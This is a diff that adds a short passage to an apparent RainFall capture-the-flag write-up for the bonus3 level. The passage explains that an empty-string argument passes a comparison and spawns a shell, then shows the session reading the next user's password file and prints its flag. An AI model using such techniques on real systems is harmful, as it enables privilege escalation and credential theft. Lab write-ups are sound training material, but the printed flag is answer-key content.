@@ -46,3 +46,11 @@ int __cdecl main(int argc, const char **argv, const char **envp)
 }
 ```
 
+As we can see here the ``ptr`` is being compared against the value of our first argument. If we provide an empty string it'll equal both to 0 and launch the shell for us.
+
+```shell
+bonus3@RainFall:~$ ./bonus3 ""
+$ whoami                                                                                                              end
+$ cat /home/user/end/.pass
+3321b6f81659f9a71c76616f606e4b50189cecfea611393d5d649f75e157353c
+```
